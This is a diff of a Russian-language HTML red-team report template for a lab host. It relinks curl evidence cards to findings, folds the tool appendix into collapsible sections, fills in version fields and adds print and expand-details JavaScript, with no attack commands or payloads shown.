-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzg3ir_zfjgnv51rv</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Размер</dt><dd>399 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwyzg3iqwtonpd&quot;&gt;nd_mwyzg3iqwtonpd&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzg3ir_zfjgnv51rv</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Размер</dt><dd>399 B</dd></div><div><dt>Связанные находки</dt><dd>Нет</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">7d03c6a9460ee9c9b7b7cb0ad9fb167098d06d47ef8001f5d95c77f226eafca7</code><button type="button" class="copy no-print" data-copy="7d03c6a9460ee9c9b7b7cb0ad9fb167098d06d47ef8001f5d95c77f226eafca7">Копировать хеш</button></div>
 
 </article>
 <article class="evidence-card" data-evidence-id="ev_mwyzfoww_tmhv9hae4u" id="evidence-ev_mwyzfoww_tmhv9hae4u">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzfoww_tmhv9hae4u</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Размер</dt><dd>301 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwyzfowwolqx09&quot;&gt;nd_mwyzfowwolqx09&lt;/a&gt;, &lt;a href=&quot;#finding-nd_mwyzg3be176uvu&quot;&gt;F-03&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzfoww_tmhv9hae4u</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Размер</dt><dd>301 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-F-03&quot;&gt;F-03&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">a6d0a42e3ee0a8e4a35863d4dfe2ed4ba00f4f1d847601501482e15ec18e50d1</code><button type="button" class="copy no-print" data-copy="a6d0a42e3ee0a8e4a35863d4dfe2ed4ba00f4f1d847601501482e15ec18e50d1">Копировать хеш</button></div>
 
 </article>
 <article class="evidence-card" data-evidence-id="ev_mwyzfcho_mwoo5m09lq" id="evidence-ev_mwyzfcho_mwoo5m09lq">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzfcho_mwoo5m09lq</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Размер</dt><dd>455 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwyzfchonu7tzg&quot;&gt;nd_mwyzfchonu7tzg&lt;/a&gt;, &lt;a href=&quot;#finding-nd_mwyzfk7s06tu9p&quot;&gt;F-02&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzfcho_mwoo5m09lq</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Размер</dt><dd>455 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-F-02&quot;&gt;F-02&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">a8c8721b39a445b5acda19690170d4dc24c8dd82d97051a70e8d74e8b885bd56</code><button type="button" class="copy no-print" data-copy="a8c8721b39a445b5acda19690170d4dc24c8dd82d97051a70e8d74e8b885bd56">Копировать хеш</button></div>
 
 </article>
 <article class="evidence-card" data-evidence-id="ev_mwyzewt4_eesba50qgr" id="evidence-ev_mwyzewt4_eesba50qgr">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzewt4_eesba50qgr</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Размер</dt><dd>571 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwyzewt31c8txq&quot;&gt;nd_mwyzewt31c8txq&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzewt4_eesba50qgr</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Размер</dt><dd>571 B</dd></div><div><dt>Связанные находки</dt><dd>Нет</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">2a39802dfe97cba8fdbf1bff8a90bc9d59bf2e260e56a4523a6f3f3954e82110</code><button type="button" class="copy no-print" data-copy="2a39802dfe97cba8fdbf1bff8a90bc9d59bf2e260e56a4523a6f3f3954e82110">Копировать хеш</button></div>
 
 </article>
 <article class="evidence-card" data-evidence-id="ev_mwyzeqe4_m9ok1l39c6" id="evidence-ev_mwyzeqe4_m9ok1l39c6">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzeqe4_m9ok1l39c6</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Размер</dt><dd>333 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwyzeqe3zchsne&quot;&gt;nd_mwyzeqe3zchsne&lt;/a&gt;, &lt;a href=&quot;#finding-nd_mwyze8zm0faaxk&quot;&gt;F-01&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzeqe4_m9ok1l39c6</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Размер</dt><dd>333 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-F-01&quot;&gt;F-01&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">8f4f3dc60872fe28894c472053db2bf40930aa2257d428c0dab5673346ac9c27</code><button type="button" class="copy no-print" data-copy="8f4f3dc60872fe28894c472053db2bf40930aa2257d428c0dab5673346ac9c27">Копировать хеш</button></div>
 
 </article>
 <article class="evidence-card" data-evidence-id="ev_mwyze1c2_e1j2e6cnd3" id="evidence-ev_mwyze1c2_e1j2e6cnd3">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>curl on http://192.168.100.101:8081/ (exit 0)</h4></header>
-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyze1c2_e1j2e6cnd3</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Размер</dt><dd>514 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwyze1c1tsy6sr&quot;&gt;nd_mwyze1c1tsy6sr&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyze1c2_e1j2e6cnd3</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Размер</dt><dd>514 B</dd></div><div><dt>Связанные находки</dt><dd>Нет</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">4a71175663546869143bf7a4a7796da46d7575f7146942d0b31143db5885908a</code><button type="button" class="copy no-print" data-copy="4a71175663546869143bf7a4a7796da46d7575f7146942d0b31143db5885908a">Копировать хеш</button></div>
 
 </article>
 <article class="evidence-card" data-evidence-id="ev_mwyzdidl_3sfs8voo83" id="evidence-ev_mwyzdidl_3sfs8voo83">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzdidl_3sfs8voo83</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:51Z</dd></div><div><dt>Размер</dt><dd>291 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwyzdidljebkdf&quot;&gt;nd_mwyzdidljebkdf&lt;/a&gt;, &lt;a href=&quot;#finding-nd_mwyze8zm0faaxk&quot;&gt;F-01&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzdidl_3sfs8voo83</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:51Z</dd></div><div><dt>Размер</dt><dd>291 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-F-01&quot;&gt;F-01&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">8c46fa58f7a60296ce03f129523dd82908225d1a9b107e48441588e9228be910</code><button type="button" class="copy no-print" data-copy="8c46fa58f7a60296ce03f129523dd82908225d1a9b107e48441588e9228be910">Копировать хеш</button></div>
 
 </article>
 <article class="evidence-card" data-evidence-id="ev_mwyzdael_440vwsirpg" id="evidence-ev_mwyzdael_440vwsirpg">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>curl on http://192.168.100.101:8081/ (exit 0)</h4></header>
-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzdael_440vwsirpg</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:51Z</dd></div><div><dt>Размер</dt><dd>668 B</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwyzdaek3hd9sv&quot;&gt;nd_mwyzdaek3hd9sv&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwyzdael_440vwsirpg</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Собрано</dt><dd>2026-11-27 12:51Z</dd></div><div><dt>Размер</dt><dd>668 B</dd></div><div><dt>Связанные находки</dt><dd>Нет</dd></div><div class="mono"><dt>Файл</dt><dd>curl-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">14b22ccca6dc5df9e8483d192f01098547c66aa9db7d732a585037c91bc884f6</code><button type="button" class="copy no-print" data-copy="14b22ccca6dc5df9e8483d192f01098547c66aa9db7d732a585037c91bc884f6">Копировать хеш</button></div>
 
 </article>
@@ -855,11 +949,15 @@ Response: exit=0 / LAB{internal_lateral_movement_flag} (evidence ev_mwyzfoww_tmh
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">b9e3d702ab5200bd837ecb3048e8eac1c282479b26b42dfe579491f297903a62</code><button type="button" class="copy no-print" data-copy="b9e3d702ab5200bd837ecb3048e8eac1c282479b26b42dfe579491f297903a62">Копировать хеш</button></div>
 
 </article>
-</div>
+</div></div>
+</details>
 </section>
-<section id="tools" class="report-section major">
+<section id="tools" class="report-section major is-secondary">
 <h2>Приложение — перечень инструментов</h2>
-<p>Инструменты, зафиксированные в проекте. Счётчики построены по записям запусков; командные строки и детали процесса в клиентский отчёт намеренно не включаются.</p><div class="table-wrap" role="region" aria-label="Приложение — перечень инструментов" tabindex="0"><table class="data-table tools-table"><caption>Приложение — перечень инструментов</caption><thead><tr><th scope="col">Инструмент</th><th scope="col">Запуски</th><th scope="col">Ненулевые коды</th><th scope="col">Этапы</th><th scope="col">Первое использование</th><th scope="col">Последнее использование</th></tr></thead><tbody><tr><td data-label="Инструмент">curl</td><td data-label="Запуски">8</td><td data-label="Ненулевые коды">0</td><td data-label="Этапы">Инвентаризация сервисов, Эксплуатация, Горизонтальное перемещение, Постэксплуатация, Повышение привилегий, Разведка, Анализ уязвимостей</td><td data-label="Первое использование">2026-11-27 12:51Z</td><td data-label="Последнее использование">2026-11-27 12:53Z</td></tr><tr><td data-label="Инструмент">nuclei</td><td data-label="Запуски">1</td><td data-label="Ненулевые коды">0</td><td data-label="Этапы">Анализ уязвимостей</td><td data-label="Первое использование">2026-11-27 13:29Z</td><td data-label="Последнее использование">2026-11-27 13:29Z</td></tr></tbody></table></div>
+<details class="section-details">
+<summary><span>Показать вспомогательный анализ</span><span class="details-hint"></span></summary>
+<div class="section-body"><p>Инструменты, зафиксированные в проекте. Счётчики построены по записям запусков; командные строки и детали процесса в клиентский отчёт намеренно не включаются.</p><div class="table-wrap" role="region" aria-label="Приложение — перечень инструментов" tabindex="0"><table class="data-table tools-table"><caption>Приложение — перечень инструментов</caption><thead><tr><th scope="col">Инструмент</th><th scope="col">Запуски</th><th scope="col">Ненулевые коды</th><th scope="col">Этапы</th><th scope="col">Первое использование</th><th scope="col">Последнее использование</th></tr></thead><tbody><tr><td data-label="Инструмент">curl</td><td data-label="Запуски">8</td><td data-label="Ненулевые коды">0</td><td data-label="Этапы">Инвентаризация сервисов, Эксплуатация, Горизонтальное перемещение, Постэксплуатация, Повышение привилегий, Разведка, Анализ уязвимостей</td><td data-label="Первое использование">2026-11-27 12:51Z</td><td data-label="Последнее использование">2026-11-27 12:53Z</td></tr><tr><td data-label="Инструмент">nuclei</td><td data-label="Запуски">1</td><td data-label="Ненулевые коды">0</td><td data-label="Этапы">Анализ уязвимостей</td><td data-label="Первое использование">2026-11-27 13:29Z</td><td data-label="Последнее использование">2026-11-27 13:29Z</td></tr></tbody></table></div></div>
+</details>
 </section>
 <section id="disclaimer" class="report-section major">
 <h2>Отказ от ответственности</h2>
@@ -868,11 +966,11 @@ Response: exit=0 / LAB{internal_lateral_movement_flag} (evidence ev_mwyzfoww_tmh
 </main>
 <footer class="report-footer">
 <p><strong>RT-20261127-F11C</strong> · КОНФИДЕНЦИАЛЬНО · Только для уполномоченного распространения.</p>
-<p>Сформировано DSH Red Team · 2026-11-27 15:09Z · Версия отчёта [REPORT VERSION] · Версия формата отчёта 1.0.0</p>
-<p class="report-pages">Страница <span data-page-current>1</span> из <span data-page-total>1</span></p>
+<p>Сформировано DSH Red Team · Версия отчёта 1.0 · Версия формата отчёта 1.0.0</p>
+<p class="report-pages">Страница <span data-page-current>1</span> из <span data-page-total>1</span> · <a class="no-print" href="#top">Наверх</a></p>
 </footer>
 </div>
-<div class="print-footer" aria-hidden="true"><span>RT-20261127-F11C · Идентификатор отчёта: [REPORT ID]</span><span class="page-of"></span></div>
+<div class="print-footer" aria-hidden="true"><span>RT-20261127-F11C · Идентификатор отчёта: RT-20261127-F11C</span><span class="page-of"></span></div>
 <script>
 (function () {
   var root = document.documentElement;
@@ -890,6 +988,23 @@ Response: exit=0 / LAB{internal_lateral_movement_flag} (evidence ev_mwyzfoww_tmh
   });
   var printButton = document.getElementById('print-report');
   if (printButton) printButton.addEventListener('click', function () { window.print(); });
+  var detailSelector = 'details.section-details, details.finding-tech';
+  var expandButton = document.getElementById('expand-details');
+  function detailNodes() {
+    return Array.prototype.slice.call(document.querySelectorAll(detailSelector));
+  }
+  function setAllDetails(open) {
+    detailNodes().forEach(function (node) { node.open = open; });
+    if (expandButton) {
+      expandButton.textContent = open
+        ? (expandButton.getAttribute('data-collapse') || '')
+        : (expandButton.getAttribute('data-expand') || '');
+    }
+  }
+  if (expandButton) expandButton.addEventListener('click', function () {
+    var anyClosed = detailNodes().some(function (node) { return !node.open; });
+    setAllDetails(anyClosed);
+  });
   var toc = document.querySelector('.toc-details');
   var lastMobile = null;
   function syncToc() {
@@ -931,10 +1046,19 @@ Response: exit=0 / LAB{internal_lateral_movement_flag} (evidence ev_mwyzfoww_tmh
       }
     });
   });
+  var printRestore = [];
   window.addEventListener('beforeprint', function () {
+    printRestore = [];
+    Array.prototype.forEach.call(document.querySelectorAll('details'), function (node) {
+      if (!node.open) { printRestore.push(node); node.open = true; }
+    });
     Array.prototype.forEach.call(document.querySelectorAll('img[loading="lazy"]'), function (img) {
       img.setAttribute('loading', 'eager');
     });
+  });
+  window.addEventListener('afterprint', function () {
+    printRestore.forEach(function (node) { node.open = false; });
+    printRestore = [];
   });
   var pageCurrentNodes = document.querySelectorAll('[data-page-current]');
   var pageTotalNodes = document.querySelectorAll('[data-page-total]');
